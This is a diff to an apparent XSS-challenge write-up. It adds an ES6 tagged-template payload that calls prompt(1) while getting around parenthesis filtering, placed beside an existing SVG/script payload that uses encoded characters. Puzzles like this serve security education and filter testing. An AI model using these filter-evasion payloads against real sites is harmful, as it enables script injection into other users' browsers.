@@ -96,6 +96,11 @@ The shortest solution is (**35 chars**):
 ```html
 <svg><script>prompt&#40;1)</script>
 ```
+
+In future we will be able to use cool ES6 solutions!
+```
+<script>eval.call`${'prompt\x281)'}`</script>
+```
  
 ### Background Info
 
